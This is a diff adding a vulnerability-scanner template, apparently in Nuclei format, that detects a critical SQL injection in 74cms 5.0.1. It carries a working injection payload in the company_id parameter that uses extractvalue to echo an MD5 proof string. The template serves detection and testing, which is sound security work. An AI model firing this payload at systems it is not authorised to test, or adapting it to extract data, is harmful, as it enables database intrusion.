@@ -1,0 +1,29 @@
+id: 74cms-sqli
+name: 74cms Sql Injection
+author: princechaddha
+severity: critical
+description: A SQL injection vulnerability exists in 74cms 5.0.1 AjaxPersonalController.class.php.
+tags:
+- 74cms
+- sqli
+- vuln
+- nuclei
+references:
+- https://github.com/possib1e/vuln/issues/3
+info:
+  cwe-id: CWE-89
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  imported-from: nuclei
+variables:
+  num: '999999999'
+requests:
+- method: GET
+  path:
+  - /index.php?m=&c=AjaxPersonal&a=company_focus&company_id[0]=match&company_id[1][0]=test") and extractvalue(1,concat(0x7e,md5(999999999))) -- a
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: word
+    words:
+    - c8c605999f3d8352d7bb792cf3fdb25b
